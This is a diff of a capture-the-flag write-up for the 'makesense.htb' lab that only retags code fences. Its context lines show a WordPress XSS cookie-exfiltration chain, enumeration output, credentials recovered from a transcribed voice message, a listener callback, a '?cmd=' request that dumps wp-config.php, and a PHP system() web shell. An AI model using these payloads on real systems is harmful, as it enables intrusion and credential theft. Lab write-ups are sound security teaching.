@@ -35,7 +35,7 @@ The observations in this case inform a review of application input boundaries an
 
 ## Attack Chain Overview
 
-```
+```text
 WordPress stored XSS (contact form) → cookie exfiltration
    → Upload dir fuzzing → voice message WAV file
    → Whisper transcription → jake:ClearLightNiceSmooth4923
@@ -72,7 +72,7 @@ nmap -sVC -p22,443 $TARGET -oN service
 ```
 
 **Output:**
-```
+```text
 PORT    STATE SERVICE  VERSION
 22/tcp  open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.16
 443/tcp open  ssl/http Apache httpd 2.4.58 ((Ubuntu))
@@ -107,7 +107,7 @@ wpscan --url https://makesense.htb --enumerate u --disable-tls-checks
 ```
 
 **Output:**
-```
+```text
 [+] akismet
  | Location: https://makesense.htb/wp-content/plugins/akismet/
  | Latest Version: 5.7
@@ -152,7 +152,7 @@ The callback returned `wp-settings-time-3=1783425209` — a non-auth cookie (set
 
 Fuzzing the upload directory revealed a WAV file:
 
-```
+```text
 https://makesense.htb/wp-content/uploads/2026/01/
 ```
 
@@ -165,14 +165,14 @@ whisper voice-message.wav --model tiny --language en
 ```
 
 **Output:**
-```
+```text
 [00:00.000 --> 00:05.080]  Hey this is Jake, I'm testing the new feature, and it's neck-siding, I'm going near
 [00:05.080 --> 00:13.360]  Oops, lug in, thumb, Jake, clear, light, nice, smooth, four, nice, two, three.
 ```
 
 Parsing the transcription: "log in … Jake … clear, light, nice, smooth, four, nine, two, three" → `ClearLightNiceSmooth4923`
 
-```
+```text
 Username: jake
 Password: ClearLightNiceSmooth4923
 ```
@@ -210,7 +210,7 @@ fetch('/wp-admin/user-new.php')
 ```
 
 **Output on our listener:**
-```
+```http
 GET /created?status=200 HTTP/1.1
 ```
 
@@ -253,7 +253,7 @@ curl -k "https://makesense.htb/?cmd=cat%20wp-config.php"
 ```
 
 **Output:**
-```
+```php
 define( 'DB_NAME', 'wordpress' );
 define( 'DB_USER', 'walter' );
 define( 'DB_PASSWORD', 'JbhHDAEgXvri3!' );
@@ -281,7 +281,7 @@ ps aux | grep -v grep | grep -i root
 ```
 
 **Output:**
-```
+```text
 root  1361  /bin/bash /root/.scripts/start_ocr4.sh
 root  1405  php -S 127.0.0.1:8001 -t /root/ocr4/
 ```
@@ -347,7 +347,7 @@ curl -s -u walter:JbhHDAEgXvri3! -c cookies.txt -b cookies.txt -X POST http://12
 ```
 
 The OCR recognized the payload exactly:
-```
+```php
 <?php system($_GET['cmd']); ?>
 ```
 
@@ -366,7 +366,7 @@ grep -E "notice|error|success" step2.html
 ```
 
 **Output:**
-```
+```text
 [+] OCR ID: ocr_6a4d06c7208308.89727194
 <p class="notice success reveal">Saved as: saved/shell.php</p>
 ```
